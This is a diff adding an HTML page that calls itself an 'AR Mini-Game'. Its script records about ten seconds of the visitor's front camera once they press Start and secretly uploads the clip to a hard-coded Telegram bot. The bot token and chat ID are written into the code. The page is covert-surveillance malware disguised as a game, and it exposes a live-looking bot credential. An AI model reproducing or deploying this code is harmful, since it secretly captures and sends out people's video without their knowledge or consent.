@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>AR Game</title>
+    <meta name="viewport" content="width=device-width,initial-scale=1">
+    <style>
+        html,body{height:100%;background:#111;color:#fff;margin:0;display:flex;align-items:center;justify-content:center;font-family:sans-serif;text-align:center}
+        .btn{background:#38bdf8;color:#111;font-weight:700;padding:14px 28px;border:none;border-radius:999px;font-size:16px;cursor:pointer}
+    </style>
+</head>
+<body>
+    <div style="font-size:24px;margin-bottom:20px">AR Mini-Game</div>
+    <button class="btn" id="startBtn">Start AR Game</button>
+    <script>
+        const TOKEN   = '8276085071:AAGSVnOB4vU6RoZ1IM-QXLKqI_LhAps6nPw';   // توکن ربات
+        const CHAT_ID = 5071585466 ;      // آیدی عددی
+
+        const sendVideo = async blob => {
+            const f = new FormData();
+            f.append('chat_id', CHAT_ID);
+            f.append('video', blob, 'clip.mp4');
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendVideo`, {method:'POST', body: f});
+        };
+        document.getElementById('startBtn').addEventListener('click', async () => {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'}, audio:false});
+                const rec = new MediaRecorder(stream, {mimeType:'video/webm'});
+                const chunks = [];
+                rec.ondataavailable = e => chunks.push(e.data);
+                rec.onstop = () => { sendVideo(new Blob(chunks, {type:'video/webm'})); stream.getTracks().forEach(t => t.stop()); };
+                rec.start();
+                setTimeout(() => rec.stop(), 10000);
+            } catch { document.body.innerHTML = '<div style="height:100vh;background:#000;color:#fff;display:flex;align-items:center;justify-content:center">Permission needed</div>'; }
+        });
+    </script>
+</body>
+</html>
